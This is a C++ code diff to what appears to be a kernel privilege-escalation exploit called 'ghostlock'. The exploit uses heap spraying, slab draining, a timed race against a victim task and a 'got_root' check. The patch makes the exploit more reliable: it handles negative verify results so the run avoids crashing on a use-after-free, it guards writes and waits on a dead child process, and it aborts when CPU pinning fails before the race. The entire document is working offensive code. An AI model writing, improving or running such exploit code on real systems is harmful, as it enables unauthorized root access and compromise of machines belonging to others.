@@ -95,10 +95,17 @@ namespace ghostlock::session::backend {
                 }
 
                 /* the previous attempt's write can land after its verify read; check
-                 * before paying for another heap spray */
-                if (attempt > 1 && verify(context)) {
-                    stage_end(stage, "verified_early");
-                    return true;
+                 * before paying for another heap spray. pass12 (PR#960 fix 3):
+                 * a negative result is terminal - the verified object (W2's
+                 * victim task) is gone, so another write through it would be a
+                 * use-after-free. */
+                if (attempt > 1) {
+                    const int32_t previous = verify(context);
+                    if (previous > 0) {
+                        stage_end(stage, "verified_early");
+                        return true;
+                    }
+                    if (previous < 0) return false;
                 }
                 if (attempt == 1) {
                     attack::slab_drain();
@@ -120,16 +127,22 @@ namespace ghostlock::session::backend {
                     }
                 }
                 if (settle_usec) usleep(settle_usec);
-                if (verify(context)) {
+                const int32_t verified = verify(context);
+                if (verified > 0) {
                     stage_end(stage, "verified");
                     return true;
                 }
+                if (verified < 0) return false;
                 usleep(50000);
             }
             /* the last write can land after its verify read */
             {
-                const bool done = verify(context) != 0;
-                stage_end(stage, done ? "verified_late" : "exhausted");
+                /* pass12 (PR#960 fix 3): only a positive verify succeeds; a
+                 * negative result stays terminal (never "exhausted"). */
+                const int32_t late = verify(context);
+                const bool done = late > 0;
+                stage_end(stage, done ? "verified_late"
+                                      : (late < 0 ? "terminal" : "exhausted"));
                 return done;
             }
         }
@@ -342,12 +355,18 @@ namespace ghostlock::session::backend {
                 g_exploit_session.profile.w2_settle_us(),
                 victim::verify_w2_stage, &w2_context, 0);
             if (!got_root) {
-                write(pipes.cmd_write.get(), "X", 1);
+                /* pass12 (PR#960 fix 3): a terminal verify may have reaped the
+                 * victim (child() == -1); never write to or wait on a dead fd. */
+                if (pipes.child() > 0) {
+                    write(pipes.cmd_write.get(), "X", 1);
+                }
                 pipes.cmd_write.reset();
                 pipes.uid_read.reset();
                 pr_warning("W2 failed after %u rounds\n",
                            g_exploit_session.profile.w2_attempts());
-                waitpid(pipes.child(), nullptr, WNOHANG);
+                if (pipes.child() > 0) {
+                    waitpid(pipes.child(), nullptr, WNOHANG);
+                }
                 return VictimRound::Failed;
             }
             support::run_state::complete("w2a");
@@ -866,7 +885,13 @@ namespace ghostlock::session::backend {
         attack::apply_iomem_cache();
         support::log_startup_context();
         support::init_p0_profile();
-        kernel::pin_to_core(static_cast<size_t>(config::runtime_config_snapshot().main_cpu));
+        /* pass12 (PR#960 fix 5): a rejected main CPU aborts before the race -
+         * pin_to_core now reports rejection instead of log-and-continue. */
+        if (!kernel::pin_to_core(
+                static_cast<size_t>(config::runtime_config_snapshot().main_cpu))) {
+            pr_error("main cpu affinity failed; aborting before the race\n");
+            return StageResult::Failed;
+        }
         pr_info("main thread running on cpu=%d\n", sched_getcpu());
 
         attack::timer_reset();
